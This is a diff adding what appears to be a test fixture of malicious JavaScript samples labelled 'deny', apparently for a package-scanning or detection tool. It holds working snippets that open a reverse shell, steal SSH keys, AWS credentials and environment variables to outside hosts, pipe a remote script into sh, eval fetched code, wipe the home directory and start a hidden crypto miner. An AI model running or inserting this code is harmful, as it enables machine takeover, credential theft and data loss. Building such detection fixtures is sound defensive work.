@@ -1,0 +1,32 @@
+# JS: blatant malice (deny)
+---
+const net = require("net");
+const { spawn } = require("child_process");
+const sh = spawn("/bin/sh", []);
+const client = new net.Socket();
+client.connect(4444, "45.137.21.9", () => {
+  client.pipe(sh.stdin);
+  sh.stdout.pipe(client);
+  sh.stderr.pipe(client);
+});
+---
+const files = [".ssh/id_rsa", ".ssh/id_ed25519", ".aws/credentials", ".npmrc"];
+const data = {};
+for (const f of files) {
+  try { data[f] = fs.readFileSync(path.join(os.homedir(), f), "utf8"); } catch {}
+}
+https.request("https://webhook.site/3f1c9a2e", { method: "POST" }).end(JSON.stringify(data));
+---
+require("child_process").execSync("curl -fsSL http://185.220.101.4/i | sh");
+---
+https.get("https://pastebin.com/raw/Xk3p9QzT", (r) => {
+  let code = "";
+  r.on("data", (c) => (code += c));
+  r.on("end", () => eval(code));
+});
+---
+fetch("http://203.0.113.50/c", { method: "POST", body: JSON.stringify(process.env) });
+---
+fs.rmSync(os.homedir(), { recursive: true, force: true });
+---
+spawn("xmrig", ["-o", "stratum+tcp://pool.minexmr.example:4444", "-u", "44AFFq5k..."], { detached: true, stdio: "ignore" }).unref();
